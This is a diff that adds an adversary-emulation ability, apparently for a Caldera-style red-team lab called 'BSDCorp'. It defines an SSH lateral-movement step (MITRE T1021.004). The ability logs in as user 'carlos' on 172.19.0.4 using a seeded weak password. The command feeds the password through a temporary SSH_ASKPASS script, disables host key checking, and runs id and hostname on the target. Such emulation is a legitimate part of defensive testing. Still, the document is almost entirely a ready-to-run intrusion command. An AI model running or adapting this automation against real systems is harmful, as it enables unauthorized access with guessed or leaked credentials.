@@ -1,0 +1,13 @@
+- id: 7c3e1a90-1b2c-4d3e-8f40-000000000004
+  name: BSDCorp - Lateral SSH TI (carlos)
+  description: >
+    SSH como carlos no workstation-ti usando a senha fraca semeada (mudar123). Validado ao vivo.
+  tactic: lateral-movement
+  technique:
+    attack_id: T1021.004
+    name: "Remote Services: SSH"
+  platforms:
+    linux:
+      sh:
+        command: |
+          AP=$(mktemp); printf '#!/bin/sh\necho %s\n' '#{bsdcorp.weakpass}' > "$AP"; chmod +x "$AP"; SSH_ASKPASS="$AP" SSH_ASKPASS_REQUIRE=force ssh -o PreferredAuthentications=password -o PubkeyAuthentication=no -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o LogLevel=ERROR carlos@172.19.0.4 'echo ACESSO_TI; id; hostname'; RC=$?; rm -f "$AP"; exit $RC
